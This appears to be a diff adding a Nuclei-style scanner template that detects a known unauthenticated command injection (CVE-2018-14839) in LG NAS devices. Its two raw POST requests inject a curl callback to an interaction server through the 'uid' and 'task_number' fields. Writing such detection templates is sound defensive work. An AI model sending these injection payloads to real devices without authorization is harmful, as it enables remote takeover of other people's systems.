@@ -1,0 +1,57 @@
+id: lg-nas-rce
+name: LG NAS Devices - Remote Code Execution
+author: gy741
+severity: critical
+description: LG NAS devices contain a pre-auth remote command injection via the "password" parameter.
+tags:
+- lg-nas
+- rce
+- oast
+- injection
+- vuln
+- nuclei
+references:
+- https://www.vpnmentor.com/blog/critical-vulnerability-found-majority-lg-nas-devices/
+- https://medium.com/@0x616163/lg-n1a1-unauthenticated-remote-command-injection-cve-2018-14839-9d2cf760e247
+- https://cve.mitre.org/cgi-bin/cvename.cgi?name=2018-10818
+info:
+  cve-id: CVE-2018-14839
+  cwe-id: CWE-78
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  remediation: 'Apply the latest firmware update provided by LG to mitigate this vulnerability.
+
+    '
+  imported-from: nuclei
+variables:
+  useragent: wjQiyi
+requests:
+- raw:
+  - 'POST /system/sharedir.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    &uid=10; curl http://{{interactsh-url}} -H ''User-Agent: wjQiyi'''
+  - 'POST /en/php/usb_sync.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    &act=sync&task_number=1;curl http://{{interactsh-url}} -H ''User-Agent: wjQiyi'''
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
+  - type: word
+    part: interactsh_request
+    words:
+    - 'User-Agent: wjQiyi'
